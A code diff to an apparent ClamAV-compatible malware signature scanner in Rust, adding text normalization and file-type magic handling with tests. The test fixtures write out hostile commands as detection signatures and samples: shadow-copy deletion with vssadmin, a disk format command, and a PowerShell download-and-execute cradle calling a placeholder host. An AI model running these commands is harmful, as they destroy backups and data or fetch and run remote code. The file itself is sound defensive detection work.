@@ -414,6 +414,8 @@ pub struct NativeIndex {
     /// Set when some section signature uses the `*` size wildcard.
     section_any_size: bool,
     patterns: super::pattern::PatternSet,
+    /// Which files ClamAV normalizes as text; see `filetypes`.
+    file_types: super::filetypes::FileTypes,
 }
 
 /// Which database families a load should consider.
@@ -528,6 +530,13 @@ impl NativeIndex {
 
         if matches!(extension.as_str(), "ndb" | "ldb" | "ldu" | "ndu") {
             return self.load_patterns(path, extension.starts_with('l'));
+        }
+        if extension == "ftm" {
+            let text = std::fs::read_to_string(path)?;
+            for line in signature_lines(&text).flatten() {
+                self.file_types.ingest(line);
+            }
+            return Ok(LoadStats::default());
         }
 
         let (family, hash_first) = match extension.as_str() {
@@ -651,13 +660,28 @@ impl NativeIndex {
             };
         }
         let truncated = file_size > sample.len() as u64;
-        let scanned = self.patterns.scan(sample, file_size, truncated);
+        let found = |name: &str| IndexMatch {
+            threat_name: name.to_owned(),
+            origin: MatchOrigin::Pattern,
+        };
+        let raw = self.patterns.scan(sample, file_size, truncated);
+        if raw.found.is_some()
+            || truncated
+            || file_size > super::textnorm::MAX_NORMALIZED_FILE
+            || !self.file_types.normalizes_as_text(sample)
+        {
+            return PatternOutcome {
+                matched: raw.found.map(found),
+                complete: raw.complete,
+            };
+        }
+        // Text ClamAV would normalize is matched again, normalized, against the signatures
+        // written for normalized text and those for any file.
+        let normalized = super::textnorm::normalize(sample);
+        let text = self.patterns.scan_normalized_text(&normalized);
         PatternOutcome {
-            matched: scanned.found.map(|name| IndexMatch {
-                threat_name: name.to_owned(),
-                origin: MatchOrigin::Pattern,
-            }),
-            complete: scanned.complete,
+            matched: text.found.map(found),
+            complete: raw.complete && text.complete,
         }
     }
 
@@ -809,6 +833,7 @@ impl NativeIndex {
             section_sha256,
             section_md5,
             patterns,
+            file_types,
             ..
         } = self;
         std::thread::scope(|scope| {
@@ -816,6 +841,7 @@ impl NativeIndex {
             scope.spawn(|| file_md5.sort());
             scope.spawn(|| section_sha256.sort());
             scope.spawn(|| section_md5.sort());
+            scope.spawn(|| file_types.build());
             patterns.build();
         });
     }
@@ -1021,7 +1047,7 @@ mod tests {
         write(
             directory.path(),
             "main.ndb",
-            "Win.Test.Family:0:*:deadbeef00112233\nUnsupported.Sig:7:*:11223344556677889900",
+            "Win.Test.Family:0:*:deadbeef00112233\nUnsupported.Sig:3:*:11223344556677889900",
         );
         let mut index = NativeIndex::new();
         let stats = index
@@ -1543,5 +1569,101 @@ mod tests {
     #[test]
     fn pe_section_digests_are_empty_for_a_non_pe_sample() {
         assert!(pe_section_digests(b"not an executable at all").is_empty());
+    }
+
+    /// A database of signatures written against normalized text, and file type magic that makes
+    /// mail and HTML something else.
+    fn text_index() -> NativeIndex {
+        let directory = tempfile::tempdir().unwrap();
+        // "vssadmin delete shadows /all /quiet", and a logical one for "iex (new-object" and
+        // "downloadstring(".
+        write(
+            directory.path(),
+            "daily.ndb",
+            &format!(
+                "Win.Test.Shadows:7:*:{}\nWin.Test.AnyFile:0:*:{}",
+                hex::encode("vssadmin delete shadows /all /quiet"),
+                hex::encode("format c: /fs:ntfs /q /y")
+            ),
+        );
+        write(
+            directory.path(),
+            "daily.ldb",
+            &format!(
+                "Win.Test.Cradle;Engine:51-255,Target:7;0&1;{};{}",
+                hex::encode("iex (new-object net.webclient)"),
+                hex::encode(".downloadstring('http")
+            ),
+        );
+        write(
+            directory.path(),
+            "daily.ftm",
+            "0:0:46726f6d3a20:Exim mail:CL_TYPE_ANY:CL_TYPE_MAIL\n\
+             1:*:3c68746d6c3e:HTML data:CL_TYPE_ANY:CL_TYPE_HTML",
+        );
+        let mut index = NativeIndex::new();
+        let stats = index
+            .load_from_directory(directory.path(), LoadOptions::default())
+            .unwrap();
+        assert_eq!(stats.patterns, 3);
+        index
+    }
+
+    fn matched(index: &NativeIndex, sample: &[u8]) -> Option<String> {
+        index
+            .evaluate_patterns(sample, sample.len() as u64, &sha("ab"), None)
+            .matched
+            .map(|found| found.threat_name)
+    }
+
+    #[test]
+    fn text_signatures_match_text_as_clamav_normalizes_it() {
+        let index = text_index();
+        let script = b"@echo off\r\nVSSADMIN   Delete\tShadows /ALL /Quiet\r\nexit\r\n";
+        assert_eq!(matched(&index, script).as_deref(), Some("Win.Test.Shadows"));
+        // UTF-16 with a byte order mark reads as the ASCII it spells.
+        let wide: Vec<u8> = [0xff, 0xfe]
+            .into_iter()
+            .chain(
+                "IEX (New-Object Net.WebClient).DownloadString('http://x/y')"
+                    .bytes()
+                    .flat_map(|byte| [byte, 0]),
+            )
+            .collect();
+        assert_eq!(matched(&index, &wide).as_deref(), Some("Win.Test.Cradle"));
+        // A signature for any file is matched against the normalized text too.
+        assert_eq!(
+            matched(&index, b"FORMAT   C: /FS:NTFS /Q /Y\r\n").as_deref(),
+            Some("Win.Test.AnyFile")
+        );
+        // The raw bytes of a file, text or not, never match a signature for normalized text.
+        let mut program = b"MZ\x90\x00".to_vec();
+        program.extend_from_slice(b"vssadmin delete shadows /all /quiet");
+        assert_eq!(matched(&index, &program), None);
+    }
+
+    #[test]
+    fn mail_html_and_partly_read_files_are_not_normalized_as_text() {
+        let index = text_index();
+        let line = b"vssadmin delete shadows /all /quiet\r\n";
+        // Mail by its magic, HTML by its tags anywhere.
+        assert_eq!(
+            matched(&index, &[b"From: x\r\n".as_slice(), line].concat()),
+            None
+        );
+        assert_eq!(
+            matched(&index, &[line.as_slice(), b"<html>"].concat()),
+            None
+        );
+        // Only the start of a larger file was read.
+        let outcome = index.evaluate_patterns(line, 1 << 20, &sha("ab"), None);
+        assert!(outcome.matched.is_none());
+        // Text past what ClamAV normalizes.
+        let mut big = line.to_vec();
+        big.resize(
+            super::super::textnorm::MAX_NORMALIZED_FILE as usize + 1,
+            b' ',
+        );
+        assert_eq!(matched(&index, &big), None);
     }
 }
